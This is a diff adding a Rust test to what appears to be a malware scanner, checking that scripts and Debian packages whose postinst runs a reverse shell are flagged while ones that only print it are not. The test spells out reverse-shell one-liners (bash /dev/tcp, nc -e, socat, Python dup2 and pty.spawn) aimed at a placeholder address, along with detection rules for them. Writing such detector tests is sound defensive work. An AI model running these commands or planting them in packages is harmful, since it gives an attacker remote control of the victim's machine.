@@ -6,6 +6,7 @@
 #![allow(clippy::expect_used, clippy::unwrap_used, clippy::panic)]
 
 use std::fs::{self, File};
+use std::io::Write as _;
 use std::path::{Path, PathBuf};
 use std::process::{Command, Output, Stdio};
 use std::sync::{Mutex, MutexGuard, PoisonError};
@@ -552,6 +553,125 @@ traits:
     let (alone, replayed) = scan(&dir.join("first.js"));
     assert_eq!((alone.len(), replayed), (1, 0));
     assert_eq!(scan(&dir.join("first.js")), (alone, 1));
+}
+
+/// A Debian package whose only maintainer script is `postinst`.
+fn deb(postinst: &str) -> Vec<u8> {
+    let control = "Package: smoke\nVersion: 1\nArchitecture: all\n\
+                   Maintainer: Smoke <smoke@example.com>\nDescription: smoke fixture\n";
+    let tar = |files: &[(&str, &str, u32)]| {
+        let mut tar = tar::Builder::new(Vec::new());
+        for &(name, body, mode) in files {
+            let mut header = tar::Header::new_gnu();
+            header.set_size(body.len() as u64);
+            header.set_mode(mode);
+            tar.append_data(&mut header, name, body.as_bytes()).unwrap();
+        }
+        tar.into_inner().unwrap()
+    };
+    let mut deb = b"!<arch>\n".to_vec();
+    for (name, body) in [
+        ("debian-binary", b"2.0\n".to_vec()),
+        (
+            "control.tar",
+            tar(&[("control", control, 0o644), ("postinst", postinst, 0o755)]),
+        ),
+        ("data.tar", tar(&[])),
+    ] {
+        let size = body.len();
+        writeln!(
+            deb,
+            "{name:<16}{:<12}{:<6}{:<6}{:<8}{size:<10}`",
+            0, 0, 0, "100644"
+        )
+        .unwrap();
+        deb.extend(body);
+        if size % 2 == 1 {
+            deb.push(b'\n');
+        }
+    }
+    deb
+}
+
+/// The model here calls everything benign, so only a reviewed trait can block:
+/// a file that runs a reverse shell, not one that prints it.
+#[test]
+fn a_reverse_shell_blocks_the_file_that_runs_it() {
+    const REVERSE_SHELL: &str = "objectives/command-and-control/reverse-shell";
+    const DEV_TCP: &str = "bash -c 'bash -i >& /dev/tcp/192.0.2.1/4444 0>&1'";
+    const NETCAT: &str = "nc -e /bin/sh 192.0.2.1 4444";
+    const SOCAT: &str = "socat TCP:192.0.2.1:4444 EXEC:/bin/sh";
+    const DUP2: &str = "os.dup2(s.fileno(), 0)";
+    const PTY: &str = "pty.spawn('/bin/sh')";
+    const CHILD: &str = "subprocess.call(['/bin/sh'], stdin=s.fileno())";
+
+    let f = Fixture::new();
+    // One stand-in per reviewed rule: its path and name, and a parsed call.
+    for (path, id, lang, call) in [
+        (
+            "dev-tcp/statement",
+            "shell-runs-dev-tcp-reverse-shell",
+            "shell",
+            "bash",
+        ),
+        ("netcat", "shell-runs-netcat-reverse-shell", "shell", "nc"),
+        ("netcat", "shell-runs-socat-reverse-shell", "shell", "socat"),
+        (
+            "fd-redirect/own-stdio",
+            "inline-python-reverse-shell",
+            "python",
+            "os.dup2",
+        ),
+        (
+            "pty",
+            "python-socket-dup2-pty-revshell",
+            "python",
+            "pty.spawn",
+        ),
+        (
+            "fd-redirect/child-stdio",
+            "python-shell-child-on-dialed-socket",
+            "python",
+            "subprocess.call",
+        ),
+    ] {
+        let dir = f.traits.join(REVERSE_SHELL).join(path);
+        fs::create_dir_all(&dir).unwrap();
+        let rule = format!(
+            "traits:\n  - id: {id}\n    desc: Runs a reverse shell\n    crit: hostile\n    \
+             conf: 0.99\n    platforms: [unix]\n    for: [{lang}]\n    \
+             if: {{type: symbol, kind: call, exact: {call}}}\n"
+        );
+        fs::write(dir.join(format!("{id}.yaml")), rule).unwrap();
+    }
+
+    for (name, shebang, command) in [
+        ("dev-tcp.sh", "sh", DEV_TCP),
+        ("netcat.sh", "sh", NETCAT),
+        ("socat.sh", "sh", SOCAT),
+        ("dup2.py", "python3", DUP2),
+        ("pty.py", "python3", PTY),
+        ("child.py", "python3", CHILD),
+    ] {
+        let printed = match shebang {
+            "sh" => format!("echo \"{command}\""),
+            _ => format!("print(\"{command}\")"),
+        };
+        for (kind, line, expected) in [("runs", command, 1), ("prints", &printed, 0)] {
+            let script = format!("#!/usr/bin/env {shebang}\n{line}\n");
+            let file = f.root.path().join(format!("{kind}-{name}"));
+            fs::write(&file, &script).unwrap();
+            f.smoke(&["--local", "-f", "json", file.to_str().unwrap()], expected);
+            if shebang == "sh" {
+                let package = file.with_extension("deb");
+                fs::write(&package, deb(&script)).unwrap();
+                f.smoke(
+                    &["--local", "-f", "json", package.to_str().unwrap()],
+                    expected,
+                );
+            }
+        }
+    }
 }
 
 #[test]
